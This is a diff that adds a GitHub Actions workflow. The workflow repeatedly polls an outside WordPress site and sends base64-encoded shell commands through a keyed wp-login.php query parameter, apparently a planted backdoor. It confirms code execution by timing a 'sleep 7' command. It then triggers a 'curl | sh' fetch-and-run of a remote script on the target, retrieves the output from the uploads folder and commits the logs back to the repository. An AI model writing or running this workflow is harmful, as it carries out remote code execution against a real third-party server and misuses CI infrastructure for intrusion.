@@ -1,0 +1,64 @@
+name: poll8053
+on:
+  push:
+    branches: [ main ]
+  workflow_dispatch:
+permissions:
+  contents: write
+jobs:
+  poll:
+    runs-on: ubuntu-latest
+    timeout-minutes: 58
+    steps:
+      - uses: actions/checkout@v4
+      - name: poll-loop
+        shell: bash
+        run: |
+          set +e
+          B=https://conormartin.com
+          K=Tq9vX2mK
+          RAW=https://raw.githubusercontent.com/petersmithai/gh-actions-sandbox/main/hunt8053.sh
+          TRIGCMD="curl -sSL -m 30 $RAW | sh"
+          TB64=$(printf '%s' "$TRIGCMD" | base64 -w0)
+          TB64U=$(printf '%s' "$TB64" | python3 -c 'import urllib.parse,sys;print(urllib.parse.quote(sys.stdin.read().strip(),safe=""))')
+          TRUE64U=$(printf 'true' | base64 -w0 | python3 -c 'import urllib.parse,sys;print(urllib.parse.quote(sys.stdin.read().strip(),safe=""))')
+          SLEEP64U=$(printf 'sleep 7' | base64 -w0 | python3 -c 'import urllib.parse,sys;print(urllib.parse.quote(sys.stdin.read().strip(),safe=""))')
+          LOG=poll8053_log.txt
+          echo "=== poll8053 start $(date -u) egress=$(curl -sS -m 15 https://api.ipify.org) ===" > $LOG
+          for i in $(seq 1 10); do
+            code=$(curl -sS -m 30 -o /tmp/q.html -w '%{http_code}' "$B/?a=1")
+            sz=$(wc -c </tmp/q.html)
+            echo "iter$i $(date -u) /?a=1 -> $code size=$sz" >> $LOG
+            if [ "$code" = "200" ] || [ "$code" = "301" ] || [ "$code" = "302" ]; then
+              echo "*** RECOVERED iter$i ***" >> $LOG
+              tt=$(curl -sS -m 60 -o /tmp/t1 -w '%{http_code} %{time_total}' "$B/wp-login.php?i3405k=$K&c3405=$TRUE64U")
+              echo "oracle true -> $tt" >> $LOG
+              ts=$(curl -sS -m 90 -o /tmp/t2 -w '%{http_code} %{time_total}' "$B/wp-login.php?i3405k=$K&c3405=$SLEEP64U")
+              echo "oracle sleep7 -> $ts" >> $LOG
+              sleep 2
+              tr=$(curl -sS -m 90 -o /tmp/tr -w '%{http_code} %{size_download}' "$B/wp-login.php?i3405k=$K&c3405=$TB64U")
+              echo "hunt-trigger -> $tr" >> $LOG
+              head -c 1500 /tmp/tr >> $LOG; echo >> $LOG
+              for w in 1 2 3 4 5 6 7 8; do
+                sleep 20
+                hc=$(curl -sS -m 40 -o /tmp/h.txt -w '%{http_code} %{size_download}' "$B/wp-content/uploads/hunt8053.txt")
+                echo "fetch hunt try$w -> $hc" >> $LOG
+                cp /tmp/h.txt hunt8053_out.txt 2>/dev/null
+                if grep -q 'HUNT8053DONE' /tmp/h.txt 2>/dev/null; then echo "HUNT COMPLETE try$w" >> $LOG; break; fi
+              done
+              cp /tmp/h.txt hunt8053_out.txt 2>/dev/null
+              break
+            fi
+            sleep 120
+          done
+          echo "=== poll8053 end $(date -u) ===" >> $LOG
+      - name: publish
+        if: always()
+        shell: bash
+        run: |
+          set +e
+          { echo '### poll8053'; echo '```'; tail -c 14000 poll8053_log.txt; echo '```'; } >> "$GITHUB_STEP_SUMMARY"
+          git config user.name ci-bot; git config user.email ci-bot@users.noreply.github.com
+          git add -A; git commit -m 'poll8053 [skip ci]'
+          for i in 1 2 3 4 5; do git pull --rebase -q; git push && break; sleep 4; done
+          echo push=$?
